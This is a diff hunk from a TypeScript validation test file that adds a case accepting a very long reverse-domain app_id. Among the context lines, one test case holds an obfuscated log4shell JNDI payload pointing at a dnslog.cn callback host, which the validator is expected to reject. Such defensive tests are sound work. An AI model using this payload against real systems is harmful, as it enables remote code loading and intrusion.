@@ -63,6 +63,7 @@ const sharedCases: [string, Patch, string[]][] = [
   ['app_id log4shell payload', { app_id: 'app_${indi:${lower:I}${lower:d}a${lower:p}://1694362129451PrwrE.4q0tv0.dnslog.cn/nik}' }, [INVALID_STRING_APP_ID]], // eslint-disable-line no-template-curly-in-string
   ['app_id with plus', { app_id: 'ee.forgr.demo+app' }, [INVALID_STRING_APP_ID]],
   ['app_id with brackets', { app_id: '[appid]' }, [INVALID_STRING_APP_ID]],
+  ['app_id longer than analytics index limit is still valid reverse-domain', { app_id: `com.${'a'.repeat(90)}.app` }, []],
   ['device_id missing', { device_id: undefined }, [MISSING_STRING_DEVICE_ID]],
   ['device_id number', { device_id: 2_000_000_000 }, [NON_STRING_DEVICE_ID]],
   ...[
